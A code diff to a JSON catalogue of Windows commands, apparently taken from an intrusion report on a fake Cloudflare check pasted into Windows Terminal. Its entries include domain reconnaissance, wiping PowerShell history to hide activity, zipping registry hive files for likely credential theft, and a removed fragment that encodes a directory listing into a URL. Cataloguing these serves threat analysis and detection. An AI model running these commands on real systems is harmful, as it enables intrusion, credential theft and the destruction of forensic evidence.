@@ -24,12 +24,6 @@
    "section": "Initial access: A fake Cloudflare check, pasted Into Windows Terminal"
   },
   {
-   "kind": "script",
-   "platform": "windows",
-   "raw": "+ '&dir=' + ([Uri]::EscapeDataString(((Get-ChildItem -EA 0 '$($pwd)\\251'",
-   "section": "Initial access: A fake Cloudflare check, pasted Into Windows Terminal"
-  },
-  {
    "kind": "command",
    "platform": "windows",
    "raw": "net user /domain",
@@ -96,7 +90,7 @@
   {
    "kind": "script",
    "platform": "windows",
-   "raw": "22:46:30 [Microsoft.PowerShell.PSConsoleReadLine]::ClearHistory() ; Clear-History ; Remove-Item (Get-PSReadlineOption).HistorySavePath -Force",
+   "raw": "[Microsoft.PowerShell.PSConsoleReadLine]::ClearHistory() ; Clear-History ; Remove-Item (Get-PSReadlineOption).HistorySavePath -Force",
    "section": "The Operator's Session, Broken Down"
   },
   {
@@ -108,7 +102,7 @@
   {
    "kind": "script",
    "platform": "windows",
-   "raw": "22:50:48 Compress-Archive -Path \"C:\\Users\\Public\\*.hive\" -DestinationPath \"C:\\Users\\Public\\123.zip\"",
+   "raw": "Compress-Archive -Path \"C:\\Users\\Public\\*.hive\" -DestinationPath \"C:\\Users\\Public\\123.zip\"",
    "section": "The Operator's Session, Broken Down"
   },
   {
